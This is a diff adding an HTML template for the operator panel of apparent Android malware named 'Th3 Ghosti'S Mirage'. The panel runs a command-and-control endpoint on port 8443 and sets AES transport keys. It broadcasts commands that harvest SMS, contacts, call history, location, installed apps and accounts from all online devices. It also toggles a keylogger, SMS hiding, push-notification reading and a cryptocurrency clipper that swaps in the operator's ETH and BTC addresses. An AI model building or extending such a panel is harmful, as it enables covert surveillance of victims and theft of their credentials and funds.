@@ -1,0 +1,131 @@
+{% extends "base.html" %}
+{% set active_tab = "endpoint" %}
+
+{% block title %}Endpoint Control — Th3 Ghosti'S Mirage{% endblock %}
+{% block header_title %}Endpoint Control (:8443){% endblock %}
+{% block header_heading %}Endpoint Control (:8443){% endblock %}
+{% block header_subtitle %}Socket Lifecycle, AES-256 Transport Keys, Broadcast &amp; Global Clipper Policy{% endblock %}
+
+{% block content %}
+<div class="builder container">
+    <div class="builder-row row gy-3 gx-4">
+        <div class="col-lg-12">
+            <div class="divider">
+                <span><i class="icon-earth"></i> Endpoint Server Lifecycle (:8443)</span>
+            </div>
+        </div>
+
+        <div class="col-lg-12">
+            <div class="control-actions" style="justify-content:space-between;">
+                <div class="status-pills">
+                    <span id="epStateBadge" class="status-pill">Status: Checking...</span>
+                    <span id="epCountsBadge" class="status-pill">Nodes: 0 / 0</span>
+                    <span id="epUptimeBadge" class="status-pill">Uptime: 0s</span>
+                    <span id="epMemBadge" class="status-pill">Sessions: 0</span>
+                </div>
+                <div class="control-actions">
+                    <button id="epStartBtn" type="button" class="btn-sm">Start</button>
+                    <button id="epRestartBtn" type="button" class="btn-sm">Restart</button>
+                    <button id="epStopBtn" type="button" class="btn-sm btn-danger">Stop</button>
+                    <button id="epClearOfflineBtn" type="button" class="btn-sm">Purge Offline</button>
+                    <button id="refreshClientsBtn" type="button" class="btn-sm">Refresh</button>
+                </div>
+            </div>
+        </div>
+
+        <div class="col-lg-4">
+            <div class="input-el">
+                <label class="input-label">AES-256 Key (16/24/32 bytes)</label>
+                <input id="cfgAesKey" class="input-style" type="text" placeholder="32-char AES key" {% if not session.get('is_admin') %}readonly{% endif %}>
+            </div>
+        </div>
+        <div class="col-lg-4">
+            <div class="input-el">
+                <label class="input-label">AES IV (16 bytes)</label>
+                <input id="cfgAesIv" class="input-style" type="text" placeholder="16-char IV" {% if not session.get('is_admin') %}readonly{% endif %}>
+            </div>
+        </div>
+        <div class="col-lg-4">
+            <div class="input-el">
+                <label class="input-label">Broadcast Command (All Online)</label>
+                <div style="display:flex;gap:8px;">
+                    <select id="broadcastCmdSelect" class="input-style">
+                        <option value="getinstallapps">getinstallapps</option>
+                        <option value="updateinjectandlistapps">updateinjectandlistapps</option>
+                        <option value="getlocation">getlocation</option>
+                        <option value="getcontacts">getcontacts</option>
+                        <option value="getsms">getsms</option>
+                        <option value="getcallhistory">getcallhistory</option>
+                        <option value="logaccounts">logaccounts</option>
+                    </select>
+                    <button id="broadcastBtn" type="button" class="button" style="white-space:nowrap;">Broadcast</button>
+                </div>
+            </div>
+        </div>
+    </div>
+</div>
+
+{% if session.get('is_admin') %}
+<section class="builder container">
+    <div class="builder-row row gy-3 gx-4">
+        <div class="col-lg-12">
+            <div class="divider">
+                <span><i class="icon-power"></i> Global Runtime Policy &amp; Clipper Overrides</span>
+            </div>
+        </div>
+
+        <div class="col-lg-5">
+            <div class="input-el">
+                <label class="input-label">Global Clipper ETH Address (Runtime Override)</label>
+                <input id="cfgClipEth" class="input-style" type="text" placeholder="0x...">
+            </div>
+        </div>
+        <div class="col-lg-5">
+            <div class="input-el">
+                <label class="input-label">Global Clipper BTC Address (Runtime Override)</label>
+                <input id="cfgClipBtc" class="input-style" type="text" placeholder="bc1...">
+            </div>
+        </div>
+        <div class="col-lg-2" style="display:flex;align-items:center;padding-top:14px;">
+            <label class="label-checkbox" style="margin:0;">
+                <input id="polClipEnabled" type="checkbox" class="input-checkbox" checked>
+                <span class="input-checkbox-status"></span>
+                <span>Clipper ON</span>
+            </label>
+        </div>
+
+        <div class="col-lg-12">
+            <div class="control-actions" style="justify-content:space-between;padding-top:4px;">
+                <div class="control-actions">
+                    <label class="label-checkbox" style="margin:0;">
+                        <input id="polPush" type="checkbox" class="input-checkbox">
+                        <span class="input-checkbox-status"></span>
+                        <span>Push checkAP Policy</span>
+                    </label>
+                    <label class="label-checkbox" style="margin:0;">
+                        <input id="polKeylogger" type="checkbox" class="input-checkbox">
+                        <span class="input-checkbox-status"></span>
+                        <span>Keylogger</span>
+                    </label>
+                    <label class="label-checkbox" style="margin:0;">
+                        <input id="polHideSms" type="checkbox" class="input-checkbox">
+                        <span class="input-checkbox-status"></span>
+                        <span>Hide SMS</span>
+                    </label>
+                    <label class="label-checkbox" style="margin:0;">
+                        <input id="polReadPush" type="checkbox" class="input-checkbox">
+                        <span class="input-checkbox-status"></span>
+                        <span>Read Push</span>
+                    </label>
+                </div>
+                <button id="saveCfgBtn" type="button" class="button button-lg">Save Server Config</button>
+            </div>
+        </div>
+    </div>
+</section>
+{% endif %}
+{% endblock %}
+
+{% block scripts_extra %}
+<script src="{{ url_for('static', filename='js/clients.js') }}"></script>
+{% endblock %}
